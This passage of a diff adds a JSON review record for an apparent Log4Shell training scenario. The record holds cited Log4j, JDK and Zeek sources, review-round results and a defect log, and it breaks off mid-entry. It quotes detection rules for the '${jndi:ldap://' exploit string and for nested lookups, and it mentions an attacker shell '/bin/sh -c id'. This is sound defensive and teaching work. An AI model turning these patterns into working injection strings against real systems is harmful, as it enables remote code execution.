+      "passage": "enableSubstitutionInVariables = true; the nested name is resolved in a separate buffer (bufName), and buf.replace(startPos, endPos, varValue) runs only if varValue != null. The inner lookup is therefore solved first, and a failed lookup leaves the original text unchanged (D-062). From reading the code, not run."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/Interpolator.java",
+      "passage": "strLookupMap.put(LOOKUP_KEY_JNDI, Loader.newCheckedInstanceOf(\"org.apache.logging.log4j.core.lookup.JndiLookup\", StrLookup.class)); the prefix before ':' selects the lookup object."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/JndiLookup.java",
+      "passage": "return Objects.toString(jndiManager.lookup(jndiName), null); catch (NamingException e) ... return null."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.17.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/Interpolator.java",
+      "passage": "if (JndiManager.isJndiLookupEnabled()) { ... strLookupMap.put(LOOKUP_KEY_JNDI, ...) }. In JndiManager of the same tag, getBooleanProperty(\"log4j2.enableJndi\" + subKey, false), so the default is false. The keys lower, upper, date and env are still registered."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.16.0/log4j-core/src/main/java/org/apache/logging/log4j/core/pattern/MessagePatternConverter.java",
+      "passage": "\"The {} option will be ignored. Message Lookups are no longer supported.\" At 2.15.0 the lookup converter is used only if the option 'lookups' is set. JndiManager 2.16.0: getBooleanProperty(\"log4j2.enableJndi\", false)."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.17.0/log4j-core/src/main/java/org/apache/logging/log4j/core/net/JndiManager.java",
+      "passage": "if (uri.getScheme() == null || uri.getScheme().equals(JAVA_SCHEME)) return context.lookup(name); otherwise \"Unsupported JNDI URI\". Confirms that 2.17.0 no longer accepts LDAP in JNDI."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.17.1/log4j-core/src/main/java/org/apache/logging/log4j/core/appender/db/jdbc/DataSourceConnectionSource.java",
+      "passage": "2.17.1 adds: if (!JndiManager.isJndiJdbcEnabled()) { LOGGER.error(\"JNDI must be enabled by setting log4j2.enableJndiJdbc=true\"); return null; }. 2.17.0 still calls new InitialContext().lookup(jndiName) here. Confirms that 2.17.1 fixes the JDBC appender."
+    },
+    {
+      "url": "https://logging.apache.org/security.html",
+      "passage": "CVE-2021-44228: versions affected [2.0-beta9, 2.3.1) and [2.4, 2.12.2) and [2.13.0, 2.15.0), CVSS 10.0. Confirms the version ranges (D-063). Note, not a defect: today this page gives 2.17.0 as the fix for CVE-2021-44832. NVD, the archived Apache page and the source code all say 2.17.1, as the file does."
+    },
+    {
+      "url": "https://web.archive.org/web/20220115000000id_/https://logging.apache.org/log4j/2.x/security.html",
+      "passage": "\"Other insufficient mitigation measures are: setting system property log4j2.formatMsgNoLookups ... to true for releases >= 2.10\" and \"Fixed in Log4j 2.17.1 (Java 8), 2.12.4 (Java 7) and 2.3.2 (Java 6): CVE-2021-44832\". Note, not a defect: the statement about formatMsgNoLookups is found in this archived version and no longer on the live page."
+    },
+    {
+      "url": "https://services.nvd.nist.gov/rest/json/cves/2.0?cveId=CVE-2021-44228",
+      "passage": "\"From log4j 2.15.0, this behavior has been disabled by default. From version 2.16.0 (along with 2.12.2, 2.12.3, and 2.3.1), this functionality has been completely removed.\" Published 2021-12-10, base score 10.0."
+    },
+    {
+      "url": "https://services.nvd.nist.gov/rest/json/cves/2.0?cveId=CVE-2021-44832",
+      "passage": "\"Apache Log4j2 versions 2.0-beta7 through 2.17.0 (excluding security fix releases 2.3.2 and 2.12.4) are vulnerable ... fixed ... in Log4j2 versions 2.17.1, 2.12.4, and 2.3.2.\""
+    },
+    {
+      "url": "https://mbechler.github.io/2021/12/10/PSA_Log4Shell_JNDI_Injection",
+      "passage": "\"So, up to Java 8u191 there is a direct path from a controlled JNDI lookup to remote classloading of arbitrary code.\" And: \"Do not rely on a current Java version to save you.\""
+    },
+    {
+      "url": "https://raw.githubusercontent.com/openjdk/jdk8u/jdk8u191-b12/jdk/src/share/classes/com/sun/naming/internal/VersionHelper12.java",
+      "passage": "Compared with tag jdk8u181-b13: 8u191 adds the check if (\"true\".equalsIgnoreCase(trustURLCodebase)) with the default \"false\"; 8u181 loads from the codebase without this check."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/openjdk/jdk8u/jdk8u181-b13/jdk/src/solaris/classes/java/lang/UNIXProcess.java",
+      "passage": "LINUX(LaunchMechanism.VFORK, LaunchMechanism.FORK): the first and default mechanism on Linux is VFORK, so the shell is a direct child of java (ppid=4418)."
+    },
+    {
+      "url": "https://docs.oracle.com/javase/8/docs/api/java/net/doc-files/net-properties.html",
+      "passage": "http.agent (default: \"Java/<version>\") defines the string sent in the User-Agent request header."
+    },
+    {
+      "url": "https://www.rfc-editor.org/rfc/rfc2713.txt",
+      "passage": "\"javaCodebase is a multivalued attribute that is used to store the location(s) of the object's class definition.\""
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v7.0.0/scripts/base/protocols/http/main.zeek",
+      "passage": "record Info: user_agent, origin, request_body_len, response_body_len, status_code. The order in log4j-evt-4 now matches (D-064)."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v7.0.0/scripts/base/protocols/ldap/main.zeek",
+      "passage": "SearchInfo: ts, uid, id, message_id, scope, deref_aliases, base_object, result_count, result. The record is written with Log::write(LDAP::LDAP_SEARCH_LOG, sm) when the search is done."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v8.0.0/testing/btest/Baseline/scripts.base.protocols.ldap.diff_port/conn.log",
+      "passage": "10.0.0.1 25936 10.0.0.2 32681 tcp ldap_tcp. LDAP is recognised on another port; the same service value stands in the baselines of 6.2.0, 7.0.0 and 7.2.0."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v6.2.0/NEWS",
+      "passage": "\"Certain ldap.log and ldap_search.log fields have been renamed from plural to singular\" and \"Zeek now includes the LDAP protocol analyzer from the zeek/spicy-ldap project\"."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/torvalds/linux/v5.10/kernel/audit.c",
+      "passage": "\" ppid=%d pid=%d auid=%u uid=%u gid=%u euid=%u suid=%u fsuid=%u egid=%u sgid=%u fsgid=%u tty=%s ses=%u\", then comm and exe; auditsc.c puts arch, syscall, success, exit, a0 to a3 and items before it and the key after it. The record has no name of the parent process."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/torvalds/linux/v5.10/net/ipv4/netfilter/nf_log_ipv4.c",
+      "passage": "\"SRC=%pI4 DST=%pI4 \", \"LEN=%u TOS=0x%02X PREC=0x%02X TTL=%u ID=%u \", \"DF \". nf_log_common.c continues with PROTO, SPT, DPT, WINDOW, RES, SYN, URGP, as in log4j-evt-6."
+    },
+    {
+      "url": "https://nginx.org/en/docs/http/ngx_http_log_module.html",
+      "passage": "log_format combined '$remote_addr - $remote_user [$time_local] \"$request\" $status $body_bytes_sent \"$http_referer\" \"$http_user_agent\"'; requests are logged \"in the context of a location where processing ends\". The header X-Api-Version is not in the default format."
+    },
+    {
+      "url": "https://rules.emergingthreats.net/open/suricata-5.0/rules/emerging-exploit.rules",
+      "passage": "sid:2034647: content:\"|24 7b|jndi|3a|ldap|3a 2f 2f|\"; nocase. Literal text only. Method note for C4: no rule engine (Suricata, Sigma, YARA) was available. The rules were checked by reading, the header patterns and the YARA file-name pattern also with equivalent regular expressions: the literal pattern hits request 1 only, the nested pattern hits request 2 only, and the YARA pattern hits 2.0-beta9 to 2.16.0 (2.17.0 through the second string) but not 2.17.1."
+    },
+    {
+      "url": "https://coreruleset.org/20211213/crs-and-log4j-log4shell-cve-2021-44228/",
+      "passage": "\"2021-12-15 09:00 CET: Added rule 1005 as new generic rule\"; \"Detect nested use of ${ - this literally kills all the evasions we have seen\"."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/coreruleset/coreruleset/main/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf",
+      "passage": "id:944150, msg:'Potential Remote Command Execution: Log4j / Log4shell'; the pattern contains a nested ${ inside ${."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/SigmaHQ/sigma/master/rules/linux/process_creation/proc_creation_lnx_susp_java_children.yml",
+      "passage": "id: d292e0af-9a18-420c-9525-ec0ac3936892, title: Suspicious Java Children Processes, ParentImage|endswith: '/java', level: high."
+    },
+    {
+      "url": "https://learn.microsoft.com/en-us/kusto/query/datatypes-string-operators",
+      "passage": "\"each string value is broken into maximal sequences of alphanumeric characters, and each of those sequences is made into a term\"; has matches whole terms. The terms EGRESS, DENY, SRC, 10, 20 and 40 all stand in log4j-evt-6."
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa21-356a",
+      "passage": "\"Be aware that there are many ways to obfuscate the exploit string.\" And: \"Organizations should block outbound LDAP or use an allowlist for outbound LDAP to known good destinations.\" It also reports widespread scanning and cryptomining."
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/news/apache-log4j-vulnerability-guidance",
+      "passage": "\"Organizations are urged to upgrade to Log4j 2.17.1 (Java 8), 2.12.4 (Java 7) and 2.3.2 (Java 6)\"."
+    },
+    {
+      "url": "https://www.cisa.gov/sites/default/files/feeds/known_exploited_vulnerabilities.json",
+      "passage": "CVE-2021-44228 dateAdded 2021-12-10; CVE-2021-45046 dateAdded 2023-05-01."
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa22-320a",
+      "passage": "\"cyber threat actors exploited the Log4Shell vulnerability in an unpatched VMware Horizon server, installed XMRig crypto mining software ...\"; the FCEB network \"was compromised by Iranian government-sponsored APT actors\"."
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa22-174a",
+      "passage": "\"Since December 2021, multiple threat actor groups have exploited Log4Shell on unpatched, public-facing VMware Horizon and UAG servers.\""
+    },
+    {
+      "url": "https://www.theregister.com/2022/03/30/log4j-malware-sophos-vmware-horizon/",
+      "passage": "\"Attempts to compromise Horizon servers are among the more targeted exploits of Log4Shell vulnerabilities because of their nature\" (Sophos, quoted). Supports the sentence that Horizon was hit especially often."
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/directives/ed-22-02-mitigate-apache-log4j-vulnerability-closed",
+      "passage": "\"CISA has closed ED 22-02 and transitioned required actions for Log4J vulnerability to CISA's BOD 22-01\"."
+    },
+    {
+      "url": "https://attack.mitre.org/campaigns/C0017/",
+      "passage": "First Seen: May 2021, Last Seen: February 2022; \"APT41 exploited CVE-2021-44207 in the USAHerds application and CVE-2021-44228 in Log4j\"; at least six U.S. state government networks."
+    },
+    {
+      "url": "https://attack.mitre.org/groups/G0096/",
+      "passage": "APT41. Associated Groups: Wicked Panda, Brass Typhoon, BARIUM."
+    },
+    {
+      "url": "https://attack.mitre.org/techniques/T1190/",
+      "passage": "Exploit Public-Facing Application, Tactic: Initial Access."
+    },
+    {
+      "url": "https://attack.mitre.org/techniques/T1059/004/",
+      "passage": "Command and Scripting Interpreter: Unix Shell, ID: T1059.004, Tactic: Execution."
+    },
+    {
+      "url": "https://www.crowdstrike.com/en-us/blog/overwatch-exposes-aquatic-panda-in-possession-of-log-4-shell-exploit-tools/",
+      "passage": "\"This led OverWatch to hunt for unusual child processes associated with the VMware Horizon Tomcat web server service\"; \"a large academic institution\"; \"AQUATIC PANDA is a China-based targeted intrusion adversary\"."
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/news/apache-log4j-vulnerability-guidance",
+      "passage": "(Updated December 28, 2021) Organizations are urged to upgrade to Log4j 2.17.1 (Java 8), 2.12.4 (Java 7) and 2.3.2 (Java 6)"
+    },
+    {
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2021-44832",
+      "passage": "Apache Log4j2 versions 2.0-beta7 through 2.17.0 (excluding security fix releases 2.3.2 and 2.12.4) are vulnerable ... fixed by limiting JNDI data source names to the java protocol in Log4j2 versions 2.17.1, 2.12.4, and 2.3.2. (read through the NVD API)"
+    },
+    {
+      "url": "https://github.com/apache/logging-log4j2/blob/rel/2.12.3/log4j-core/src/main/java/org/apache/logging/log4j/core/appender/db/jdbc/DataSourceConnectionSource.java",
+      "passage": "2.12.3 still calls new InitialContext().lookup(jndiName) directly. The check JndiManager.isJndiJdbcEnabled() appears only in rel/2.12.4, as it does in rel/2.17.1 compared with rel/2.17.0."
+    },
+    {
+      "url": "https://mbechler.github.io/2021/12/10/PSA_Log4Shell_JNDI_Injection",
+      "passage": "That \"oversight\" was only addressed later as CVE-2018-3149 in Java 8u191 ... So, up to Java 8u191 there is a direct path from a controlled JNDI lookup to remote classloading of arbitrary code."
+    },
+    {
+      "url": "https://mbechler.github.io/2018/11/01/Java-CVE-2018-3149/",
+      "passage": "That means that starting with Java 11.0.1 and 8u191, directly getting remote code execution from ..."
+    },
+    {
+      "url": "https://bugzilla.redhat.com/show_bug.cgi?id=1639834",
+      "passage": "The issue was fixed in Oracle JDK 11.0.1, 8u191, 7u201, and 6u211. (Not named by the scenario.)"
+    },
+    {
+      "url": "https://github.com/apache/logging-log4j2/blob/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/Interpolator.java",
+      "passage": "strLookupMap.put(LOOKUP_KEY_JNDI, Loader.newCheckedInstanceOf(\"org.apache.logging.log4j.core.lookup.JndiLookup\", StrLookup.class));"
+    },
+    {
+      "url": "https://github.com/apache/logging-log4j2/blob/rel/2.17.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/Interpolator.java",
+      "passage": "if (JndiManager.isJndiLookupEnabled()) { ... strLookupMap.put(LOOKUP_KEY_JNDI, ..."
+    },
+    {
+      "url": "https://github.com/apache/logging-log4j2/blob/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/pattern/MessagePatternConverter.java",
+      "passage": "if (workingBuilder.charAt(i) == '$' && workingBuilder.charAt(i + 1) == '{') { ... config.getStrSubstitutor().replace(event, value). The 2.16.0 and 2.17.1 versions contain no such search."
+    },
+    {
+      "url": "https://github.com/apache/logging-log4j2/blob/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/StrSubstitutor.java",
+      "passage": "The inner expression is substituted in a copy (bufName). The buffer is replaced only if varValue != null, so a failed lookup leaves the text unchanged."
+    },
+    {
+      "url": "https://github.com/apache/logging-log4j2/blob/rel/2.17.1/log4j-core/src/main/java/org/apache/logging/log4j/core/net/JndiManager.java",
+      "passage": "getBooleanProperty(PREFIX + subKey, false); lookup() accepts only the scheme java, otherwise \"Unsupported JNDI URI\"."
+    },
+    {
+      "url": "https://logging.apache.org/security.html",
+      "passage": "CVE-2021-44228: Versions affected [2.0-beta9, 2.3.1) ∪ [2.4, 2.12.2) ∪ [2.13.0, 2.15.0); 10.0 CRITICAL"
+    },
+    {
+      "url": "https://web.archive.org/web/20220110000000/https://logging.apache.org/log4j/2.x/security.html",
+      "passage": "Other insufficient mitigation measures are: setting system property log4j2.formatMsgNoLookups ... to true for releases >= 2.10. Also: Upgrade to Log4j 2.3.2 (for Java 6), 2.12.4 (for Java 7), or 2.17.1 (for Java 8 and later)."
+    },
+    {
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2021-44228",
+      "passage": "From log4j 2.15.0, this behavior has been disabled by default. From version 2.16.0 (along with 2.12.2, 2.12.3, and 2.3.1), this functionality has been completely removed. (read through the NVD API)"
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa21-356a",
+      "passage": "Be aware that there are many ways to obfuscate the exploit string. ... Organizations should block outbound LDAP or use an allowlist for outbound LDAP to known good destinations. For Java 7 it names 2.12.3, but only as of December 22, 2021, before CVE-2021-44832."
+    },
+    {
+      "url": "https://github.com/zeek/zeek/blob/v6.2.0/NEWS",
+      "passage": "``base_objects: vector of string`` is now ``base_object: string`` ... ``scopes: set[string]`` is now ``scope: string``"
+    },
+    {
+      "url": "https://github.com/zeek/zeek/blob/v7.0.0/scripts/base/protocols/http/main.zeek",
+      "passage": "we record the original host header, including any port specification if present"
+    },
+    {
+      "url": "https://coreruleset.org/20211213/crs-and-log4j-log4shell-cve-2021-44228/",
+      "passage": "2021-12-15 09:00 CET : Added rule 1005 as new generic rule. / Detect nested use of ${"
+    },
+    {
+      "url": "https://github.com/coreruleset/coreruleset/blob/main/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf",
+      "passage": "id:944150 ... msg:'Potential Remote Command Execution: Log4j / Log4shell'; the pattern matches ${ followed within 15 characters by another ${, or by jndi or ctx"
+    },
+    {
+      "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_susp_java_children.yml",
+      "passage": "id: d292e0af-9a18-420c-9525-ec0ac3936892 ... ParentImage|endswith: '/java'"
+    },
+    {
+      "url": "https://github.com/torvalds/linux/blob/v5.10/kernel/audit.c",
+      "passage": "\" ppid=%d pid=%d auid=%u uid=%u gid=%u\" ... the parent appears only as a number"
+    },
+    {
+      "url": "https://github.com/torvalds/linux/blob/v5.15/arch/x86/entry/syscalls/syscall_64.tbl",
+      "passage": "59 64 execve sys_execve"
+    },
+    {
+      "url": "https://github.com/torvalds/linux/blob/v5.10/net/ipv4/netfilter/nf_log_ipv4.c",
+      "passage": "\"SRC=%pI4 DST=%pI4 \" ... \"LEN=%u TOS=0x%02X PREC=0x%02X TTL=%u ID=%u \""
+    },
+    {
+      "url": "https://openjdk.org/jeps/254",
+      "passage": "char array, using two bytes (sixteen bits) for each character ... Release 9"
+    },
+    {
+      "url": "https://attack.mitre.org/campaigns/C0017/",
+      "passage": "APT41 campaign conducted between May 2021 and February 2022 ... exploited CVE-2021-44207 in the USAHerds application and CVE-2021-44228 in Log4j"
+    },
+    {
+      "url": "https://www.sophos.com/en-us/blog/horde-of-miner-bots-and-backdoors-leveraged-log4j-to-attack-vmware-horizon-servers",
+      "passage": "The attempts to leverage Horizon, which continued and grew in number throughout January"
+    }
+  ],
+  "rounds": [
+    {
+      "round": 1,
+      "design": 1,
+      "kind": "full",
+      "checks": {
+        "A1": "fail",
+        "A2": "pass",
+        "A3": "pass",
+        "A4": "pass",
+        "A5": "pass",
+        "A6": "pass",
+        "B1": "pass",
+        "B2": "pass",
+        "B3": "pass",
+        "B4": "pass",
+        "B5": "pass",
+        "B6": "pass",
+        "B7": "pass",
+        "B8": "pass",
+        "B9": "pass",
+        "B10": "pass",
+        "B11": "pass",
+        "B12": "pass",
+        "B13": "pass",
+        "C1": "not-run",
+        "C2": "not-run",
+        "C3": "not-run",
+        "C4": "not-run",
+        "C5": "not-run",
+        "D1": "not-run",
+        "D2": "not-run",
+        "D3": "not-run",
+        "D4": "not-run",
+        "D5": "not-run"
+      },
+      "reviewers": {},
+      "minutes": 1.4
+    },
+    {
+      "round": 2,
+      "design": 1,
+      "kind": "full",
+      "checks": {
+        "A1": "pass",
+        "A2": "pass",
+        "A3": "pass",
+        "A4": "pass",
+        "A5": "pass",
+        "A6": "pass",
+        "B1": "pass",
+        "B2": "pass",
+        "B3": "pass",
+        "B4": "pass",
+        "B5": "pass",
+        "B6": "pass",
+        "B7": "pass",
+        "B8": "pass",
+        "B9": "pass",
+        "B10": "pass",
+        "B11": "pass",
+        "B12": "pass",
+        "B13": "pass",
+        "C1": "fail",
+        "C2": "fail",
+        "C3": "fail",
+        "C4": "fail",
+        "C5": "fail",
+        "D1": "not-run",
+        "D2": "not-run",
+        "D3": "not-run",
+        "D4": "fail",
+        "D5": "not-run"
+      },
+      "reviewers": {
+        "C": "fact-reviewer-b01",
+        "D": "blind-reviewer-b01"
+      },
+      "minutes": 1.4,
+      "lateReviews": [
+        "C",
+        "D"
+      ],
+      "blindReviewer": "blind-reviewer-b01",
+      "blindAnswer": "An attacker sends ordinary-looking input containing a hidden lookup instruction, and when the server's logging component writes it down, it obeys the instruction, connects out to the attacker's server, and fetches and runs malicious code (remote code execution through a logging library, like Log4Shell). Filters are bypassed by obfuscating the string, and the cure is to block outbound connections, update or remove the vulnerable lookup function, and check which software contains it.",
+      "realismScores": {
+        "shape": 3,
+        "proportion": 4,
+        "light": 4,
+        "place": 3,
+        "movement": 3
+      }
+    },
+    {
+      "round": 3,
+      "design": 1,
+      "kind": "full",
+      "checks": {
+        "A1": "pass",
+        "A2": "pass",
+        "A3": "pass",
+        "A4": "pass",
+        "A5": "pass",
+        "A6": "pass",
+        "B1": "pass",
+        "B2": "pass",
+        "B3": "pass",
+        "B4": "pass",
+        "B5": "pass",
+        "B6": "pass",
+        "B7": "pass",
+        "B8": "pass",
+        "B9": "pass",
+        "B10": "pass",
+        "B11": "pass",
+        "B12": "pass",
+        "B13": "pass",
+        "C1": "fail",
+        "C2": "fail",
+        "C3": "fail",
+        "C4": "pass",
+        "C5": "fail",
+        "D1": "pass",
+        "D2": "pass",
+        "D3": "pass",
+        "D4": "fail",
+        "D5": "not-run"
+      },
+      "reviewers": {
+        "C": "fact-reviewer-b01-r3",
+        "D": "blind-reviewer-b01-r3"
+      },
+      "minutes": 1.6,
+      "blindReviewer": "blind-reviewer-b01-r3",
+      "blindAnswer": "A message that looks harmless contains a hidden instruction to call back, and the person inside who processes it contacts the attacker and lets the attacker's device in, which takes over the servers. Before opening the choices I thought of a call-back trick (callback phishing with a remote-access tool), with a filter being bypassed by breaking up the forbidden sign.",
+      "realismScores": {
+        "shape": 3,
+        "proportion": 4,
+        "light": 4,
+        "place": 4,
+        "movement": 3
+      }
+    },
+    {
+      "round": 4,
+      "design": 2,
+      "kind": "full",
+      "checks": {
+        "A1": "pass",
+        "A2": "pass",
+        "A3": "pass",
+        "A4": "pass",
+        "A5": "pass",
+        "A6": "pass",
+        "B1": "pass",
+        "B2": "pass",
+        "B3": "pass",
+        "B4": "pass",
+        "B5": "pass",
+        "B6": "pass",
+        "B7": "pass",
+        "B8": "pass",
+        "B9": "pass",
+        "B10": "pass",
+        "B11": "pass",
+        "B12": "pass",
+        "B13": "pass",
+        "C1": "fail",
+        "C2": "fail",
+        "C3": "pass",
+        "C4": "pass",
+        "C5": "fail",
+        "D1": "pass",
+        "D2": "pass",
+        "D3": "pass",
+        "D4": "fail",
+        "D5": "not-run"
+      },
+      "reviewers": {
+        "C": "fact-reviewer-b01-r4",
+        "D": "blind-reviewer-b01-r4b"
+      },
+      "minutes": 1.4,
+      "blindReviewer": "blind-reviewer-b01-r4b",
+      "blindAnswer": "This looks like a trick in which an outsider hands in a harmless-looking contact note, the note is written into a record, and the person who records it then calls the number on it, so the victim contacts the attacker and lets a harmful remote-access device into the server room. A disguised version of the same note gets past the filter, and the fix is to switch off or replace the rule that makes the recorder call back; my closest name for it was callback phishing.",
+      "realismScores": {
+        "shape": 3,
+        "proportion": 4,
+        "light": 4,
+        "place": 3,
+        "movement": 4
+      }
+    },
+    {
+      "round": 5,
+      "design": 2,
+      "kind": "full",
+      "checks": {
+        "A1": "pass",
+        "A2": "pass",
+        "A3": "pass",
+        "A4": "pass",
+        "A5": "pass",
+        "A6": "pass",
+        "B1": "pass",
+        "B2": "pass",
+        "B3": "pass",
+        "B4": "pass",
+        "B5": "pass",
+        "B6": "pass",
+        "B7": "pass",
+        "B8": "pass",
+        "B9": "pass",
+        "B10": "pass",
+        "B11": "pass",
+        "B12": "pass",
+        "B13": "pass",
+        "C1": "fail",
+        "C2": "fail",
+        "C3": "pass",
+        "C4": "pass",
+        "C5": "pass",
+        "D1": "pass",
+        "D2": "pass",
+        "D3": "pass",
+        "D4": "fail",
+        "D5": "not-run"
+      },
+      "reviewers": {
+        "C": "fact-reviewer-b01-r5",
+        "D": "blind-reviewer-b01-r5"
+      },
+      "minutes": 1.7,
+      "blindReviewer": "blind-reviewer-b01-r5",
+      "blindAnswer": "This looks like callback phishing: an outsider sends a harmless-looking message with a phone number, the number is broken up so that a filter does not recognise it, and an employee calls the number. During the call the attacker gets the employee to let in and install a remote-access device or program, which then takes over the systems.",
+      "realismScores": {
+        "shape": 3,
+        "proportion": 4,
+        "light": 4,
+        "place": 4,
+        "movement": 4
+      }
+    },
+    {
+      "round": 6,
+      "design": 2,
+      "kind": "full",
+      "checks": {
+        "A1": "pass",
+        "A2": "pass",
+        "A3": "pass",
+        "A4": "pass",
+        "A5": "pass",
+        "A6": "pass",
+        "B1": "pass",
+        "B2": "pass",
+        "B3": "pass",
+        "B4": "pass",
+        "B5": "pass",
+        "B6": "pass",
+        "B7": "pass",
+        "B8": "pass",
+        "B9": "pass",
+        "B10": "pass",
+        "B11": "pass",
+        "B12": "pass",
+        "B13": "pass",
+        "C1": "pass",
+        "C2": "pass",
+        "C3": "pass",
+        "C4": "pass",
+        "C5": "fail",
+        "D1": "pass",
+        "D2": "pass",
+        "D3": "pass",
+        "D4": "fail",
+        "D5": "pass"
+      },
+      "reviewers": {
+        "C": "fact-reviewer-b01-s1",
+        "D": "blind-reviewer-b01-r6"
+      },
+      "minutes": 1.6,
+      "blindReviewer": "blind-reviewer-b01-r6",
+      "blindAnswer": "This could stand for callback phishing: a message that carries only a phone number, disguised to get past the mail filter, makes the victim call the attacker. On the call, the fake helper gets the victim to open the door and install a remote access tool herself, which gives the attacker control of the systems.",
+      "realismScores": {
+        "shape": 4,
+        "proportion": 4,
+        "light": 4,
+        "place": 4,
+        "movement": 4
+      }
+    }
+  ],
+  "defects": [
+    {
+      "id": "D-001",
+      "check": "A1",
+      "severity": "S1",
+      "observed": "test fails: keeps section data identical after the trip through the prepared JSON file",
+      "expected": "All tests pass.",
+      "section": "package",
+      "state": "FIXED",
+      "foundInRound": 1,
+      "foundBy": "qc-tool",
+      "cause": "process",
+      "repair": "Regenerated the prepared scenario data after the camera change",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-002",
+      "check": "A1",
+      "severity": "S1",
+      "observed": "test fails: content checks of the inspector",
+      "expected": "All tests pass.",
+      "section": "package",
+      "state": "FIXED",
+      "foundInRound": 1,
+      "foundBy": "qc-tool",
+      "cause": "process",
+      "repair": "Regenerated the prepared scenario data after the camera change",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-003",
+      "check": "C2",
+      "severity": "S1",
+      "section": "step-2",
+      "observed": "The conn.log sample (log4j-evt-3) has \"service\":\"ldap\". The same value is taught in the key spec EVIDENCE, in detectionAndEvidence, on the briefing board (l4b-logs), on the step-2 board and in the clip Log4jStep2LookupClip (\"service=ldap\").",
+      "expected": "Zeek writes \"ldap_tcp\" in the field service for LDAP over TCP. Its own test baselines show \"tcp ldap_tcp\" in v6.1.0, v7.0.0, v8.0.0 and master, also on a non-standard port: https://github.com/zeek/zeek/blob/v7.0.0/testing/btest/Baseline/scripts.base.protocols.ldap.diff_port/conn.log . The name comes from \"protocol analyzer LDAP_TCP over TCP\" in https://github.com/zeek/zeek/blob/master/src/analyzer/protocol/ldap/ldap.evt and to_lower() in scripts/base/protocols/conn/main.zeek. Change it in all these places.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The value is ldap_tcp in the log, key spec, boards and clip, as in the Zeek source.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-004",
+      "check": "C4",
+      "severity": "S1",
+      "section": "step-2",
+      "observed": "Sigma rule of log4j-evt-3: 'service: ldap' (an exact value).",
+      "expected": "The rule matches the sample only because the sample is wrong. A real Zeek conn.log has service=ldap_tcp, and Sigma compares the whole value, so the rule never fires. Use for example 'service|contains: ldap', which also covers combined values. Source: https://github.com/zeek/zeek/blob/v7.0.0/testing/btest/Baseline/scripts.base.protocols.ldap.diff_port/conn.log",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The Sigma rule uses service|contains: ldap and matches the sample.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-005",
+      "check": "C3",
+      "severity": "S1",
+      "section": "step-4",
+      "observed": "log4j-evt-7 is dated 2021-12-14 09:29:22 and shows the rebuilt server running log4j-core 2.17.1 (protocolOrEventId, sizeOrCode, boards, clip 4).",
+      "expected": "2.17.1 did not exist on that day. The release notes say \"2.17.1 Release date 2021-12-27\" (https://logging.apache.org/log4j/2.x/release-notes.html), and Maven Central lists the directory with 2021-12-27 23:30 ( https://repo1.maven.org/maven2/org/apache/logging/log4j/log4j-core/ ). On 14 December 2021 the newest release was 2.16.0 (2021-12-13). Move the event, its raw log and its offset to 28 December 2021 or later, or use a later story date for the whole scenario.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The story moved to 28 December 2021 and the retest to 29 December, after the release of 2.17.1.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-006",
+      "check": "C5",
+      "severity": "S2",
+      "section": "step-4",
+      "observed": "processTree: the java process of the rebuilt server (PID 6230, status normal) has ppid 5102. PID 5102 is the attacker's shell /bin/sh -c id on the old server.",
+      "expected": "Contradiction inside the file: step 4, the board and clip 4 say that PID 6230 runs on a new image, and 'sh -c id' ends at once. The clean service cannot be a child of the malicious shell. It should have ppid 1 (like PID 4418) or the PID of a service manager on the new server.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "process",
+      "repair": "systemd PID 1 is the root process, so the page no longer rewrites the parents; station A now checks this.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-007",
+      "check": "C4",
+      "severity": "S2",
+      "section": "step-1",
